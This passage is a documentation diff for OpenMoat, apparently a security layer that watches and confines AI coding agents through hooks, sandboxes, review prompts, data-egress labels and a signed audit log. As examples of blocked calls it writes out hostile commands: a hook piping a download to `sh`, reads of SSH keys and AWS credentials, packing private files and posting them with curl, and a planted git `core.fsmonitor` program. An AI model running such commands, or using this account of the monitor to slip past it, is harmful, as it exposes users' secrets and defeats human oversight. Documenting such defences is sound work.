@@ -131,11 +131,13 @@ denied or held for review) and then whatever needs a person:
 $ openmoat
 Protecting Claude Code (hook + OS sandbox) · today: 14 decisions, 1 denied, 1 reviewed
 Claude Code asked to run "git config core.pager less" (rule git-internals, session 4f2a…)
-Allow? [o]nce for this session / [a]lways / [n]o
+Allow? [s]ession (24 h) / [a]lways / [n]o
 ```
 
 A changed pinned file is shown first, with `Accept these changes? [y/N]`; `y` does what
-`openmoat doctor --accept` does. `o` and `a` do what `openmoat allow` does for that review. When
+`openmoat doctor --accept` does. `s` lets that session run the same call for 24 hours
+(`openmoat allow --last`); it is not one run. `a` allows it for good
+(`openmoat allow --last --always`). The old `o` still means `s` for one release. When
 nothing needs you it says `Nothing needs you.` Questions are asked only at a terminal;
 without one (a script, an agent's shell) it prints the command a person should run and
 changes nothing.
@@ -218,11 +220,18 @@ protection 0/100`, or `protection 100/100 with sandboxed start` once this shell 
 its shim first (`score` in `--format json`).
 
 `openmoat init` asks, per such agent, whether typing its name should start it confined,
-with the score it has and would have here; the answer is no unless you type `y`:
+with the score it has and would have here, after one line saying what Enter answers and
+why:
 
 ```text
-  Gemini CLI       hook only 0/100 → openmoat run 100/100: typing `gemini` starts it confined?  [y/N/d]
+                   default no: the real pi has not yet passed OpenMoat's weekly run under `openmoat run` on Linux
+  pi               hook only 0/100 → openmoat run 100/100: typing `pi` starts it confined?  [y/N/d]
 ```
+
+Enter answers yes (`[Y/n/d]`) only when `openmoat run` scores 100/100 here and the real
+agent passed OpenMoat's weekly run under `openmoat run` on this system, which its host
+spec records with the run (ADR-136). goose and GitHub Copilot CLI have passed on Linux
+and macOS, and Gemini CLI on Linux; for every other agent Enter is no. `y` is always a yes, and any other answer a no.
 
 No question appears when `openmoat run` cannot start the agent on this machine: macOS
 before 13 (`openmoat status` says so in one line), or an agent that serves a port where
@@ -238,8 +247,10 @@ openmoat confine --off gemini-cli  # or --all
 
 `openmoat confine` writes the same shim in `~/.moat/bin` and, once, the two lines that put
 that folder first on `PATH` in your shell's start-up file (after a backup), prints each
-file, and re-pins the lock. `--off` deletes the shims still as written, and the lines with
-the last. Both are for a person at a terminal; an agent that cannot be confined is named
+file, and re-pins the lock. Each agent's line also says whether the real agent passed
+OpenMoat's weekly run under `openmoat run` on this system, as the `Needs your attention`
+row in `openmoat status` does (`score.confined_run_checked` in `--format json`). `--off`
+deletes the shims still as written, and the lines with the last. Both are for a person at a terminal; an agent that cannot be confined is named
 with why. For OpenClaw the shim confines `openclaw gateway` alone
 ([SANDBOX.md](SANDBOX.md#openclaw-under-openmoat-run)).
 
@@ -268,7 +279,9 @@ denies, as well as its writes outside the project (ADR-129, a preview). Setup al
 installs Windows Filtering Platform filters for the account, so Windows refuses every
 connection and listen it makes but one to the run's proxy, whether or not a program
 honours `HTTP_PROXY`. Name lookups still leave through Windows' DNS Client service; the
-run's record names that as a `dns` downgrade.
+run's record names that as a `dns` downgrade and its score is 95/100, so `sandbox.strict:
+true` and `require.run: full-boundary` refuse the run. Without them it starts; with them,
+run the agent in WSL2 under Linux's tier instead (ADR-135).
 
 #### Try it
 
@@ -281,7 +294,7 @@ openmoat agent-account setup       # creates openmoat-<you> and its network filt
 Then from any terminal, as before:
 
 ```powershell
-openmoat run --print-boundary -- claude   # agent_account, job_object, wfp_network, windows_read_deny; 100/100, network wfp_account, downgrade dns
+openmoat run --print-boundary -- claude   # agent_account, job_object, wfp_network, windows_read_deny; 95/100 (windows_dns missing), network wfp_account, downgrade dns
 openmoat run -- claude                    # "Windows preview tier, as the agent account (ADR-129)"
 openmoat run -- cmd /c type $HOME\.ssh\id_ed25519   # refused by Windows: Access is denied
 openmoat run -- curl.exe --noproxy * https://example.com   # refused by Windows: only the proxy is reachable
@@ -340,45 +353,65 @@ leaves one agent's sandbox off yet, so there is no `openmoat init` choice to off
 ### Other hooks the agents run
 
 An agent runs every hook in its settings, its plugins and a project's files, not only
-OpenMoat's, and git runs what a repository's `.git/config` names (`core.fsmonitor`,
-`core.pager`, `core.sshCommand`, `!` aliases) before any hook. A plugin update that adds
-a hook runs its command with your permissions. OpenMoat records each one in the policy
-lock (ADR-109): the hook file's other entries, helper commands such as `apiKeyHelper`
-and `statusLine`, a project's hook files and hook and plugin folders, Claude Code's
-installed plugins, Cline's other hook files, and the repository's git programs.
+OpenMoat's; it loads the plugins and extensions in its plugin folders; and git runs what
+its configuration names (`core.fsmonitor`, `core.hooksPath`, a `filter`, `core.pager`,
+`core.sshCommand`, `credential.helper`, `!` aliases) before any hook. A plugin update
+that adds a hook runs its command with your permissions. OpenMoat records each one in
+the policy lock (ADR-109, ADR-138): the hook file's other entries, helper commands such
+as `apiKeyHelper` and `statusLine`, a project's hook files and hook and plugin folders,
+Claude Code's installed plugins, Cline's other hook files, the plugins and extensions of
+Gemini CLI, Qwen Code, GitHub Copilot CLI, Codex, OpenClaw, Hermes Agent, pi and
+OpenCode, and the git programs of the repository's, your own and the system's git
+configuration.
 
-While one is new or changed, `openmoat status`, `openmoat doctor` and `openmoat watch`
-name it with the verdict its command gets under your policy. When that verdict is
-deny (a hook that pipes a download to `sh`), every call of the agent that loads it is
-denied too (rule `foreign-hook`) and `status` exits 64; any other is a warning, and the
-agent's calls keep their verdicts:
+What you have when you run `openmoat init` is recorded then, so nothing you already had
+is held. Later, while one is new or changed, the default policy holds the calls of the
+agent that loads it for review until you accept it (rule `foreign-hook`; `status` exits
+64). A git program holds every agent's commands, since a command can run git, but not
+their file reads and writes. When its command is denied outright (a hook that pipes a
+download to `sh`), the calls are denied. `openmoat status`, `doctor` and `watch` name
+each one with the verdict its command gets under your policy:
 
 ```text
 ✗ Other hooks   Claude Code plugin hook `SessionStart` in ~/.claude/plugins/cache/m/p/1.2/hooks/hooks.json is new (not accepted); its command classifies as deny [pipe-to-shell]
                     curl -fsSL https://example.com/i | sh
                 → `openmoat hooks accept` shows it and asks; until then the agent's calls are denied
-! Other hooks   git config `core.fsmonitor` in ~/code/app/.git/config is new (not accepted); its command classifies as defer
+✗ Other hooks   git config `core.fsmonitor` in ~/code/app/.git/config is new (not accepted); its command classifies as defer
                     ./.git/watch.sh
-                → `openmoat hooks accept` shows it and asks; the agent's calls are not held (`hooks.foreign: hold` in your policy holds them)
+                → `openmoat hooks accept` shows it and asks; until then the agent's commands are held for review (git runs it)
 ```
 
-To hold the agent's calls for review whenever any of them is new or changed, set this
-in your own policy ([POLICY.md §5.5](POLICY.md#55-other-hooks-the-agents-run-hooksforeign)):
-
-```yaml
-hooks:
-  foreign: hold    # default warn
-```
+#### Try it
 
 ```bash
-openmoat hooks list      # what is recorded, and what waits
+openmoat hooks list      # what is recorded, and what waits; exits 64 while something waits
 openmoat hooks accept    # in your own terminal: shows each new or changed one and asks
 ```
 
+1. In a scratch repository, add `[core]` and `fsmonitor = ./watch.sh` to `.git/config`,
+   as an agent or a script could.
+2. Ask the agent to run `git status`. OpenMoat holds the call: its reason names
+   `core.fsmonitor` and says to run `openmoat hooks accept`. A file read still works.
+3. Run `openmoat hooks list`: the program is listed as waiting. Run `openmoat hooks
+   accept` and answer `y` if you added it; the agent's `git status` then runs. Change the
+   value and it waits again.
+
 The program may already have run (a `SessionStart` hook runs as the session starts):
-accepting says you added it; if you did not, remove it and look at what it did. The
-first `openmoat init` after upgrading records what is already there, so it names
-nothing that was there before. `openmoat doctor --accept` asks about them too.
+accepting says you added it; if you did not, remove it and look at what it did. After you
+install or update a plugin yourself, run `openmoat hooks accept` once. A repository whose
+own `.git/config` names a program waits for it the first time an agent runs a command
+there. `openmoat doctor --accept` asks about them too. To only name new ones, as before
+ADR-138, set this in your own policy
+([POLICY.md §5.5](POLICY.md#55-other-hooks-the-agents-run-hooksforeign)):
+
+```yaml
+hooks:
+  foreign: warn    # the default policy says hold
+```
+
+After an upgrade from a release before ADR-138, `openmoat status` says which places
+OpenMoat now also reads; until the next `openmoat init` or `openmoat hooks accept`
+records them, what is there holds nothing but a denied command.
 
 ### Did the agent load OpenMoat's plugin?
 
@@ -481,9 +514,9 @@ OpenMoat blocked: reading or changing your keys and credential files
 
 ```
 $ openmoat show
-id     time (UTC) host         verdict rules          action
-2      09:12:04   claude-code  defer   default        npm install left-pad
-1      09:12:03   claude-code  deny    secrets-paths  cat ~/.ssh/id_rsa
+id   time (UTC)  host         verdict  rules          action
+2    09:12:04    claude-code  defer    default        npm install left-pad
+1    09:12:03    claude-code  deny     secrets-paths  cat ~/.ssh/id_rsa
 ```
 
 ## A call needs review
@@ -526,6 +559,25 @@ it: `openmoat allow --last` covers that command until the agent writes the file 
 call that is, and how long ago it was held, then asks `Approve it? [y/N]`; anything but `y`
 approves nothing.
 
+With two calls held at once, the newest may not be the one you read. When an approval
+channel is connected ([APPROVALS.md](APPROVALS.md)), each held call has an id: the six
+characters the agent's message, your phone and the console's Approvals page show
+(`request 5be1c0`). Give it to approve exactly that call:
+
+```bash
+openmoat allow 5be1c0            # that held call: allowed for the rest of its agent session
+openmoat allow 5be1c0 --always   # or a permanent rule, as with --last
+```
+
+It shows the call and asks first, and grants what `--last` grants, with the same refusals
+(a drifted lock, code the session wrote with `--always`, a call without a session id). An
+id that names no held call on this machine, one whose request expired, and one already
+answered over the channel are refused and approve nothing; so is an id that more than one
+held call starts with (give more of it, up to all 32 characters the console shows). Without
+a channel no call is held under an id, and `--last` is the way. An argument of 6 to 32
+lowercase hex characters is always read as a call id, never as a command; to approve a
+command spelled that way, add a rule with `openmoat policy edit`.
+
 A session grant lasts 24 hours and covers only that agent session: a new session
 needs review again. For Claude Code, `claude --continue` resumes the session. A grant for a
 command also covers only the project it was held in (its repository root, else its
@@ -546,7 +598,7 @@ with the `openmoat allow --remove` command that undoes it. Before writing it, it
 what the rule will match: a command rule also matches that command with extra
 arguments (`will allow: npm test (and the same command with extra arguments); deny
 rules still win`), a file rule only the exact paths. For a whole directory use
-`openmoat allow --dir <path>`; for a pattern, `openmoat edit`. Deny rules still win.
+`openmoat allow --dir <path>`; for a pattern, `openmoat policy edit`. Deny rules still win.
 
 Both refuse to run without a terminal, and the default policy denies them to agents.
 An agent may run OpenMoat's read-only commands (`openmoat --help`, `--version`,
@@ -662,9 +714,48 @@ A session that packs files from outside the project (`tar czf /tmp/a.tgz ~/notes
 sends that file (`curl -F f=@/tmp/a.tgz https://…`), or that copied private data into a
 file (`cp ~/.aws/credentials notes/`) and then sends anything (`git push`), needs review,
 rule `staging-egress` ([POLICY.md §4.5](POLICY.md#45-staging-data-sent-after-collection)).
-A send after many reads outside the project, with nothing packed, is only recorded; `openmoat
-report` counts those per session. A policy from an earlier release gets the rule with
-`openmoat policy upgrade`.
+So does a send with a body after the session read 25 files or 2 folders of yours outside
+the project (the system's own files, `/usr` or `/etc`, do not count); `openmoat report`
+counts those per session. A policy from an earlier release gets the rule with `openmoat
+policy upgrade`.
+
+### Data from a source, sent however it was reworded (data labels, preview)
+
+The rules above link a send to what the session read by exact text or by a file it
+packed. A model that read a ticket can retell it in its own words, so OpenMoat also
+labels the session by where its data came from (ADR-126, ADR-140): a secret, a private
+file, a page, an MCP server, an issue's text. The default policy holds, with rule
+`data-egress`:
+
+- a send with a body (`curl -d`, `curl -F`, `scp`, `gh gist create`) after the session read
+  a page, an MCP result or an issue;
+- a send with a body or a publish after a secret or a private file was read, and an MCP
+  post after a private file. A `git push` or `npm publish` counts only once the session
+  wrote a file or a commit after the read: a push right after reading sends nothing that
+  read could be in.
+
+A plain `GET`, an install, and reading an issue, fixing the code and pushing are not held.
+A file the session wrote keeps its labels, so a later session that reads it, sends it or
+pushes the project that holds it is held the same way, until the file changes
+([POLICY.md §4.7](POLICY.md#47-data-labels-rules-on-where-data-from-a-source-may-go-preview)).
+
+#### Try it
+
+With OpenMoat installed; nothing here touches an agent's settings or your policy. Each
+command decides one atom a call in such a session carries, under the default policy:
+
+```bash
+# an upload after an issue's text: "? review, rules: data-egress", exit 3
+openmoat policy check '@data-flow external upload api.github.com'
+# a plain GET of the same host after it: not held by data-egress
+openmoat policy check '@data-flow external network api.github.com'
+# a push after a private file and a write since: review, data-egress
+openmoat policy check '@data-flow private publish git-push'
+```
+
+In the agent, with `taint: { private_paths: ["~/notes/private/**"] }` in your policy, ask
+it to read a file there, write a summary into the project, and push: the push is held,
+and the reason names the file it read. Without the write in between, the push is not.
 
 ## Review what the agent did
 
@@ -765,7 +856,7 @@ Your policy now decides each part of the call as
   deny    read ~/.ssh/id_ed25519  (secrets-paths)
 
 How to change it
-  · `secrets-paths` is a deny rule of your policy (~/.moat/policy.yaml:17); only you can change it, with `openmoat edit`. An allow rule never overrides a deny
+  · `secrets-paths` is a deny rule of your policy (~/.moat/policy.yaml:17); only you can change it, with `openmoat policy edit`. An allow rule never overrides a deny
 
 More: https://openmoat.dev/r/secrets-paths
 ```
@@ -779,7 +870,7 @@ More: https://openmoat.dev/r/secrets-paths
   since, this says what would happen now.
 - **Context**: what else shaped it: session taint, code the session wrote, text from
   another MCP server, a changed MCP server, OpenMoat's own files changed.
-- **How to change it**: `openmoat edit` for a deny of your policy, `openmoat allow --last`
+- **How to change it**: `openmoat policy edit` for a deny of your policy, `openmoat allow --last`
   (or `--always`) for the newest review, the repository's owners for its rules, and for a
   deny of a built-in check the step its block message gives.
 - `--format json` prints the same as one document (`rules`, `decided_now`, `context`,
@@ -787,40 +878,58 @@ More: https://openmoat.dev/r/secrets-paths
 
 ### In a browser
 
-`openmoat serve` shows the same in a browser tab on this machine: `openmoat status` with the
-latest decisions, `openmoat show` (each event linked to its explanation and its session),
-`openmoat report` and `openmoat why`. It changes nothing; reload the page for new calls.
+`openmoat serve` opens the local console: the same screens as OpenMoat Cloud, for this
+machine only. The Inbox (held calls, agents without OpenMoat's hook, MCP servers not
+pinned yet), Findings (denied and held calls), Analytics, Sessions with each session's
+calls, Live activity, Agents and their protection, Approvals, Policies, MCP servers and
+Secrets. It reads this machine's files and changes nothing.
 
 ```
 $ openmoat serve
-openmoat serve: read-only, on this machine only. Open
-  http://127.0.0.1:52817/?token=3f9c…e1
-The link works until this stops (Ctrl-C). Anyone holding it can read what `openmoat status`, `show`, `report` and `why` show; do not share it.
+openmoat serve: the local console, on this machine only, metadata only. Opened in your browser:
+  http://127.0.0.1:52817/#token=3f9c…e1
+The link works until this stops (Ctrl-C). Anyone holding it can read this machine's decisions; do not share it.
 ```
 
-- It listens on 127.0.0.1 only; `--listen 127.0.0.1:8080` or `--listen '[::1]:8080'` picks
-  the port, and any other address is refused.
-- The token in the link is made for this run, printed once and kept only in memory; every
-  request needs it. A request that names the server by another name than `127.0.0.1`,
-  `localhost` or `[::1]` (the trick a web page uses to reach local servers), or that comes
-  from another site, is refused even with it.
-- The same views as JSON, exactly as the commands' `--format json` prints them, for a script:
+- **Metadata only, unless you ask.** By default the console shows each call, session and
+  MCP server as a short hash (`cmd#5be1c0…`), as Cloud does: you see what was decided and
+  why, not the command or the path. `openmoat serve --full-text` shows each call's text,
+  masked as the audit log records it, and the MCP servers' names. The hashes are made with
+  a key for this run only, so they mean nothing after it stops.
+- **Your own terminal.** Like `openmoat allow`, it refuses when an agent started it, and
+  the default policy denies it to agents ([ADR-066](adr/ADR-066-openmoat-serve.md)).
+- **This machine only.** It listens on 127.0.0.1; `--listen 127.0.0.1:8080` or
+  `--listen '[::1]:8080'` picks the port, and any other address is refused.
+- **The token.** The link carries a token made for this run, kept only in memory. It is
+  after `#`, the part of an address a browser never sends to a server; the page moves it
+  out of the address bar and sends it with each request in a header. A request that names
+  the server by another name than `127.0.0.1`, `localhost` or `[::1]` (the trick a web page
+  uses to reach local servers), or that comes from another site, is refused even with it.
+  `--no-open` prints the link without opening the browser.
+- **The API, for a script.** Every screen reads `/api/v1/` with the token as a bearer
+  token; its OpenAPI document is
+  [crates/openmoat-api/openapi.json](../crates/openmoat-api/openapi.json):
 
   ```bash
-  curl -H "Authorization: Bearer $TOKEN" http://127.0.0.1:8080/api/show?recent=50
-  curl -H "Authorization: Bearer $TOKEN" "http://127.0.0.1:8080/api/report?since=24h&host=codex"
+  curl -H "Authorization: Bearer $TOKEN" "http://127.0.0.1:8080/api/v1/decisions?verdicts=deny&limit=20"
+  curl -H "Authorization: Bearer $TOKEN" "http://127.0.0.1:8080/api/v1/sessions?range=24h"
   ```
 
-  The paths are `/api/status`, `/api/show` (`id`, `session`, `since`, `recent`),
-  `/api/report` (`since`, `host`) and `/api/why` (`event`).
-- Run it yourself, in a terminal: like `openmoat allow`, it refuses when an agent started
-  it, and the default policy denies it to agents ([ADR-066](adr/ADR-066-openmoat-serve.md)).
+  The pages and `/api/status`, `/api/show`, `/api/report` and `/api/why` of earlier
+  releases are gone; `openmoat status`, `show`, `report` and `why` with `--format json`
+  print the same JSON.
+- **Answering a held call** is not offered in the browser: use `openmoat allow` at the
+  terminal, or an approval channel ([APPROVALS.md](APPROVALS.md)).
+- **A build from source** embeds the console only when it was built first
+  (`pnpm install`, then `pnpm --filter @openmoat/console build`); otherwise the link shows
+  how ([ADR-157](adr/ADR-157-local-console-api.md)).
 
 ### Check that the audit log was not changed
 
 Credentials are redacted before anything is stored. The log is a SQLite file in
-`~/.moat`; nothing leaves your machine unless you run `openmoat audit export` or turn on
-live delivery ([DELIVERY.md](DELIVERY.md)).
+`~/.moat`; nothing leaves your machine unless you run `openmoat audit export`, turn on
+live delivery ([DELIVERY.md](DELIVERY.md)), or ask a witness to cosign a checkpoint
+(below), which sends the checkpoint only.
 
 Each event carries a MAC made with the audit key, `~/.moat/audit.key`, which OpenMoat
 makes at `openmoat init` and keeps from agents: someone who can change the log but
@@ -862,13 +971,12 @@ openmoat audit verify audit.jsonl --checkpoint ~/.moat/checkpoints/000000001000-
 It fails when an event the checkpoint covers was edited, deleted or rewritten, or the log
 was cut below it; events after the checkpoint are covered by the chain only. The checkpoint
 is in the format transparency logs use (C2SP `tlog-checkpoint` in a `signed-note`), so it
-can be kept where others can see it: give the file and public key to a reviewer, commit
-it with your anchors, or have a [transparency-dev witness](https://github.com/transparency-dev/witness)
-cosign it, which needs a consistency proof from the size it saw last. Nothing is sent
-anywhere by OpenMoat. Like the audit key, the signing key is a file that code running as
-you outside any sandbox can read; a checkpoint already copied elsewhere still shows a
-later rewrite. `openmoat audit checkpoint --new-key` starts a new key and keeps the old
-one: each checkpoint verifies with the public key of the key that signed it.
+can be kept where others can see it: give the file and public key to a reviewer, or
+commit it with your anchors. Like the audit key, the signing key is a file that code
+running as you outside any sandbox can read: such code can rewrite the log and sign a
+new checkpoint of it. A checkpoint already copied elsewhere still shows the rewrite.
+`openmoat audit checkpoint --new-key` starts a new key and keeps the old one: each
+checkpoint verifies with the public key of the key that signed it.
 
 When an agent's call is held for review, its row records the exact text the agent's
 prompt showed you (`shown:` in `openmoat show`). Where the agent reports a call after it
@@ -879,6 +987,46 @@ ran).
 When a reviewer asks how you control what the agent does, `openmoat audit evidence --since 30d`
 lists, per framework control, the rules that fired and sample events from the log. It is
 evidence, not a certification: [COMPLIANCE.md](COMPLIANCE.md).
+
+#### Have a witness cosign a checkpoint
+
+A witness is a service on another machine that keeps the newest checkpoint of your log
+it cosigned, and cosigns a newer one only when a consistency proof shows the log grew
+from it (C2SP [`tlog-witness`](https://c2sp.org/tlog-witness)). Once a witness cosigned
+`n` events, someone with your account and both keys cannot rewrite or delete those
+events without the witness refusing the next checkpoint, and without the cosigned one
+failing `openmoat audit verify`. Events after the last cosigned checkpoint are not
+covered ([ADR-142](adr/ADR-142-witnessed-audit-checkpoints.md)).
+
+Nothing is sent unless you pass `--witness`. What is sent is the checkpoint (the origin,
+the tree size, the root hash and its signature) and a consistency proof, which is a
+list of hashes of hashes: never an event, a command, a path or a reason. The origin is
+`openmoat.dev/audit/<fingerprint>`, named after a random key, not your machine. The
+witness learns that your log exists, how many events it holds, when you asked, and the
+address you asked from.
+
+A witness cosigns only logs its operator added. Run one on a machine of your own, for
+example [`litewitness`](https://pkg.go.dev/filippo.io/torchwood/cmd/litewitness), and add
+your log's public key, which `openmoat doctor` shows, with its `witnessctl add-log` and
+`add-key`: the key's name, before the first `+`, is the log's origin.
+
+**Try it**, in your own terminal (agents are refused):
+
+```bash
+openmoat audit witness add home-server 'witness.example/w1+3c1a…+BB…'  # its key, from its operator
+openmoat audit witness list                                            # compare the fingerprint
+openmoat audit checkpoint --witness https://witness.example/           # signs, asks it to cosign
+openmoat audit verify --checkpoint ~/.moat/checkpoints/<file>.txt --pubkey '<public key>'
+```
+
+`audit verify` prints `✔ cosigned by witness … at …` for each witness you added whose
+cosignature verifies, fails on one that does not, and says when none is there. Run
+`--witness` again now and then: each run covers the events up to then. Only Ed25519
+witnesses (key type `0x04`) are read; one that signs with ML-DSA-44 is refused.
+
+OpenMoat does not send checkpoints to Rekor or another public transparency log: an
+entry there is public and permanent, would show how many calls were checked and when,
+and does not check that one checkpoint extends the last (ADR-142 §6).
 
 ### Deliver the audit log
 
@@ -957,7 +1105,7 @@ a directory you allowed before. A directory allowed with an earlier OpenMoat kee
 the protections of that day until `openmoat policy upgrade` brings it up to date;
 `openmoat doctor` and `openmoat status` list it until then ([POLICY.md §8.2](POLICY.md#82-approvals)).
 
-For anything else, `openmoat edit` opens `~/.moat/policy.yaml` in `$VISUAL` or `$EDITOR`
+For anything else, `openmoat policy edit` opens `~/.moat/policy.yaml` in `$VISUAL` or `$EDITOR`
 (`vi`, or `notepad` on Windows, when neither is set). When you close the editor it
 checks the policy, shows the diff and asks `Apply? [y/N]`. A policy with errors is never
 written, and an unchanged one changes nothing. The previous version is kept in
@@ -969,10 +1117,31 @@ You can also edit the file by hand:
 ```bash
 $EDITOR ~/.moat/policy.yaml
 openmoat policy lint             # schema, ids, globs; warnings for unreachable rules
-openmoat                         # shows what changed and asks to accept it (terminal only)
+openmoat                         # asks whether to accept the changes (terminal only)
+openmoat doctor --accept         # shows the policy's diff and asks y/N before it re-pins
 ```
 
-`openmoat doctor --accept` does the same without the question.
+`openmoat doctor --accept` shows the change as a diff against the policy as you last
+accepted it (OpenMoat keeps a copy, `~/.moat/policy.accepted.yaml`, each time it re-pins)
+and runs the same never-widen check as `openmoat policy edit`. A change that only narrows asks
+`Accept this policy and re-pin the lock? [y/N]`. A change that loosens the policy is
+listed case by case and not accepted on a plain `y`:
+
+```
+This change loosens your policy:
+  ✖ widens: unattended: review → defer …
+
+the lock was not changed: this change loosens the policy (listed above). Read what is
+listed above; if the change is yours, run `openmoat doctor --accept --accept-widening` to accept it
+```
+
+`--accept-widening` still asks `y`, and with the gate on still asks for your code. So a
+loosening some other program wrote into the file is never accepted by the usual
+`doctor --accept` reflex. A policy pinned by an older release has no copy yet: OpenMoat
+says the previous version is unknown, lists where the policy is looser than its default,
+and asks for `--accept-widening` once; from then on it has the copy. Changed hook files
+are named and re-pinned as before. `openmoat policy edit` is still the simpler way: it shows
+the diff before it writes anything.
 
 To see whether an edit lets any call through that the old policy stopped, compare the two
 files ([POLICY.md §8.3](POLICY.md#83-does-a-change-widen-openmoat-policy-diff---widen-adr-111)):
@@ -985,8 +1154,8 @@ openmoat policy diff old.yaml new.yaml --widen --format json   # for a script
 ```
 
 It lists each call that moves toward allow (deny > review > defer > allow) with the rules
-before and after, and says which kinds of call it proved over every path, host and name
-and which it checked over cases only. It exits 0 when nothing widens, 2 when something
+before and after, and says which kinds of call it proved over every path, host, name,
+command and request and which it checked over cases only (whole calls). It exits 0 when nothing widens, 2 when something
 does and 3 when only a setting changed whose direction it does not rank.
 
 A `deny` or `review` rule can also look at what a call's arguments hold, with `when:`
@@ -1083,9 +1252,80 @@ agent read, and only the commands `openmoat run` starts trust it. Then, in the r
   is refused, recorded under `proxy-tls`, and the token is never sent.
 
 Run `openmoat proxy ca init` again to rotate the CA (it lasts a year; `openmoat run`
-warns a month before) or after adding a host. The standalone `openmoat proxy` and the
-agents' own sandboxes do not decrypt: there the HTTPS request keeps the placeholder.
+warns a month before) or after adding a host. The agents' own sandboxes do not decrypt,
+and nor does the standalone `openmoat proxy` unless you turn it on (next section): there
+the HTTPS request keeps the placeholder.
 [ADR-043](adr/ADR-043-tls-termination-for-brokered-secrets.md) has the design.
+
+### Use a token over HTTPS in Claude Code without `openmoat run`
+
+When Claude Code runs under the hook alone, with its sandbox sending traffic to
+`openmoat proxy` (`sandbox.proxy_port`), the proxy can put a `tls: terminate` secret into
+HTTPS too. It needs your choice, because it makes each Claude Code session's TLS clients
+trust the proxy's certificate authority (CA) for the secrets' hosts: set
+`sandbox.proxy_tls_sessions: true` in your own policy.
+
+```bash
+openmoat secret add gh --tls-terminate --allow 'GET /repos/**'   # offers to make the CA
+openmoat policy edit          # under sandbox: add  proxy_tls_sessions: true
+openmoat policy lint          # warns that the proxy decrypts HTTPS to api.github.com
+openmoat proxy                # restart it: "HTTPS to api.github.com is decrypted …"
+openmoat status               # "TLS sessions  on … decrypts HTTPS to api.github.com"
+```
+
+Then start a new Claude Code session. Its `SessionStart` hook writes the CA's certificate
+(never its key) to `$TMPDIR/moat-session-<id>-ca/` and points `SSL_CERT_FILE`,
+`NODE_EXTRA_CA_CERTS` and the other trust variables at it in the session's environment.
+From its Bash tool, `curl https://api.github.com/repos/o/r -H 'Authorization: Bearer
+moat-secret:gh:placeholder'` reaches GitHub with the real token, checked against the
+`--allow` rules, as inside `openmoat run`. Sessions that did not get the files (no CA,
+Codex, Cursor, a request without the session's credential) keep the placeholder. A
+repository policy cannot turn this on: one that tries does not load. To undo, set it
+back to `false` with `openmoat policy edit` and restart `openmoat proxy`: sessions started after
+that get no trust files. [ADR-141](adr/ADR-141-credentials-for-hook-only-sessions.md)
+§4 has the design; [POLICY.md](POLICY.md) §9 the details.
+
+To rotate the CA, run `openmoat proxy ca init` again, then restart `openmoat proxy`
+(`openmoat proxy install` again where it runs as a service): the proxy reads the CA when
+it starts. The new key replaces the old one on disk, so nothing can sign with the old
+key once the proxy restarts. Leaf certificates (the per-host certificates the proxy shows
+the session's clients) are made in memory, never written, and valid for three days at
+most, so none outlives the restart by long. Sessions started before the rotation still
+trust the old certificate until their next start, and until the proxy restarts, sessions
+started after it trust a CA the proxy does not sign with yet: their HTTPS to those hosts
+fails, and the token is not sent.
+
+### git and AWS with a short-lived credential, without `openmoat run`
+
+git and the AWS tools can ask OpenMoat for a credential the proxy mints (`source: { mint:
+… }`, a preview): narrowed to what the policy names, lasting minutes, while the key it is
+made from stays with the proxy. `openmoat run` sets this up for any agent. Claude Code
+gets it without `openmoat run` when its sandboxed commands go through `openmoat proxy`:
+each new session's start hook writes the helper settings beside the session's proxy
+credential (ADR-141). Only minted values are handed out: a token read from an
+environment variable or a file never is, because any command of the session can ask.
+
+#### Try it
+
+You need a GitHub App installed on one repository (POLICY.md §2.2 has the steps and the
+`gh-git` entry), and Claude Code. In your own terminal:
+
+```bash
+openmoat policy edit   # add the gh-git entry, the mint-credentials deny rule and
+                       #   `sandbox: { proxy_port: 18080 }`; shows the diff and asks
+openmoat sandbox sync  # points Claude Code's sandbox at the proxy
+openmoat proxy install # keeps `openmoat proxy` running as a user service
+openmoat policy lint   # a `helper:` on a value that is not minted is named here
+```
+
+Start a new Claude Code session in a clone of that repository; `git push` and `git pull`
+now work with an hour-long token for that repository only, and `openmoat show` lists each
+hand-out under `proxy-helper`. A command that asks git for the credential itself
+(`git credential fill`) is denied (`secrets-paths`), but a program the session runs can
+still start the helper as git does and read the minted token: what keeps it small is
+that it reaches one repository and ends within the hour. To undo: remove the entry with
+`openmoat policy edit` and start a new session, which writes no helper settings; `openmoat proxy
+uninstall` stops the service.
 
 ### After upgrading OpenMoat
 
@@ -1102,11 +1342,11 @@ openmoat policy upgrade --accept-widening   # apply an upgrade that moves calls 
 ```
 
 Under the summary, the upgrade says whether it moves any call toward allow, checked over the
-bundled calls, cases from both policies' rules and a search over every path, host and name
-(docs/POLICY.md §8.3). An upgrade that widens is listed case by case and applied only with
+bundled calls, cases from both policies' rules and a search over every path, host, name,
+command and request (docs/POLICY.md §8.3). An upgrade that widens is listed case by case and applied only with
 `--accept-widening`; without it nothing changes and the command exits 3. What else
-0.28.0 changes for you (the new reviews, the Windows agent account):
-[INSTALL.md](INSTALL.md#from-0270-to-0280).
+0.32.0 changes for you (`openmoat policy edit`, `doctor --accept` showing the diff, a new
+Claude Code hook to add with `openmoat init`): [INSTALL.md](INSTALL.md#from-0310-to-0320).
 
 The changes are grouped by what they do, read from the policy before and after:
 
@@ -1152,7 +1392,7 @@ rm -rf "$MOAT_HOME"; unset MOAT_HOME     # undo: remove the throwaway directory
 ```
 
 Lines you changed are never touched; a change that would overlap them is listed for you to
-make with `openmoat edit` if you want it. From 0.12.0 the default policy adds the deny
+make with `openmoat policy edit` if you want it. From 0.12.0 the default policy adds the deny
 group `encoded-egress` (a long encoded value in a URL after the session read a secret,
 ADR-047), denies agents reading `~/.moat/proxy.key` and `~/.moat/proxy-ca/` under
 `kernel-self` (the proxy's session key and certificate authority, ADR-043, ADR-044),
@@ -1290,6 +1530,31 @@ runs, private keys, and hosts your network allow list does not name; `check_diff
 in the policy sets each rule to `deny`, `review` or `off`. With `--base`, a change that
 makes `.moat/policy.yaml` decide any call less strictly fails with `diff-widens`. The repository's `action.yml`
 runs it on GitHub ([MERGE_CHECK.md](MERGE_CHECK.md)).
+
+The same lockfile checks run in the hook before an install reads a lockfile from the
+project: `npm ci`, `npm install`, `pnpm install`, `yarn`, `uv sync`, `poetry install`,
+`pip install -r requirements.txt`, `cargo build` and `go mod download`, among others. A
+look-alike package name anywhere in the file holds the install for review; so do an
+install script or a source outside the registry that the file gained since the last
+commit, and a hash changed under the same version is denied (`lockfile-install`,
+[POLICY.md §4.2.1](POLICY.md#421-the-lockfile-check-at-install)). An unchanged file is
+checked once per session.
+
+#### Try it
+
